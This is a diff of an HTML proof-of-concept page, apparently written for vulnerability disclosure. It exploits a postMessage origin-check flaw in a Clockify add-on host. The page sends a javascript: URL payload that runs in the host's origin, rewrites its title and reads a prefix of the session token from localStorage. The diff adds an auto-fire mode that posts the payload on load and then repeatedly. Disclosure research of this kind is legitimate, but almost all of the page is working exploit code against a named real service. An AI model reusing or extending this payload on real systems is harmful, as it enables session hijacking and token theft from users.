@@ -15,22 +15,21 @@
 <body>
 <h1>Add-on sandbox-escape PoC</h1>
 <p class="muted">
-  This page is the add-on, loaded by the host in a cross-origin iframe from
-  <code>0xmrma.github.io</code>. It is NOT <code>app.clockify.me</code>.
-  The button posts one <code>navigate</code> / <code>redirect</code> window event to the host.
+  This page is the add-on. It is served from <code>0xmrma.github.io</code> and is therefore a
+  genuinely <strong>cross-origin</strong> document relative to <code>app.clockify.me</code>.
+  It posts one <code>navigate</code>/<code>redirect</code> window event to the host.
+  Append <code>?auto=1</code> to post automatically on load.
 </p>
 
 <button id="go">Send navigate/redirect to host</button>
 
-<p class="muted">Sent payload:</p>
+<p class="muted">Payload sent:</p>
 <pre id="sent"></pre>
-<p class="muted">What the host did (read back from the host document title):</p>
-<pre id="out">not run yet</pre>
 
 <script>
-// Proof payload. Runs in the HOST's origin if the host assigns it to its own location.href.
-// It only writes to the host's document.title and reads a 12-char prefix of the session token
-// so the video shows same-origin storage is readable. Nothing is transmitted anywhere.
+// Executes in the HOST's origin if the host assigns it to its own location.href.
+// It only writes the host's document.title and reads a 12-char prefix of the session token,
+// so a video shows same-origin storage is readable. Nothing is transmitted anywhere.
 var PAYLOAD = "javascript:void(document.title='PWNED-ORIGIN:'+location.host"
             + "+' tokenPrefix:'+String(localStorage.getItem('token')).slice(0,12))";
 
@@ -41,13 +40,19 @@ var msg = JSON.stringify({
 
 document.getElementById('sent').textContent = msg;
 
-document.getElementById('go').onclick = function(){
-  // the host's listener authenticates by event.source === addonIframe.contentWindow,
-  // never by event.origin, so this cross-origin frame is accepted.
+function fire(){
+  // The host's listener authenticates by event.source === addonIframe.contentWindow and
+  // never checks event.origin, so this cross-origin frame is accepted.
   parent.postMessage(msg, "*");
-  document.getElementById('out').textContent =
-    "message posted to parent. Check the host tab's title / run the verifier.";
-};
+}
+
+document.getElementById('go').onclick = fire;
+
+// auto-fire so the parent needs no interaction inside this cross-origin frame
+if (location.search.indexOf('auto=1') !== -1) {
+  setTimeout(fire, 300);
+  setInterval(fire, 1500);
+}
 </script>
 </body>
 </html>
